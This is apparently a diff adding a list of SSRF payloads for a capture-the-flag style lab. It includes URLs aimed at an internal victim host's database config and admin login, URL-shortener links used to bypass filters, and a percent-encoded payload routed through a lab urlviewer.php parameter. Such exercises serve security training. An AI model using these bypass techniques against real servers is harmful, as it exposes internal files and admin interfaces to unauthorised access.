@@ -1,0 +1,16 @@
+http://eqst-ssrf-victim.com/include/db_conf.php
+
+https://shorturl.at/6MzEv
+
+https://tinyurl.com/36afsrdc
+
+http://eqst-ssrf-victim.com:8098/admin.php?login_id=adminID&login_pwd=adminPW
+
+%68%74%74%70%3a%2f%2f%65%71%73%74%2d%73%73%72%66%2d%76%69%63%74%69%6d%2e%63%6f%6d%3a%38%30%39%38%2f%61%64%6d%69%6e%2e%70%68%70%3f%6c%6f%67%69%6e%5f%69%64%3d%61%64%6d%69%6e%49%44%26%6c%6f%67%69%6e%5f%70%77%64%3d%61%64%6d%69%6e%50%57
+
+https://lab.eqst.co.kr:8097/ssrf_3/urlviewer.php?url=%68%74%74%70%3a%2f%2f%65%71%73%74%2d%73%73%72%66%2d%76%69%63%74%69%6d%2e%63%6f%6d%3a%38%30%39%38%2f%61%64%6d%69%6e%2e%70%68%70%3f%6c%6f%67%69%6e%5f%69%64%3d%61%64%6d%69%6e%49%44%26%6c%6f%67%69%6e%5f%70%77%64%3d%61%64%6d%69%6e%50%57&read=%ED%8E%98%EC%9D%B4%EC%A7%80+%EB%B3%B4%EA%B8%B0
+
+
+
+
+
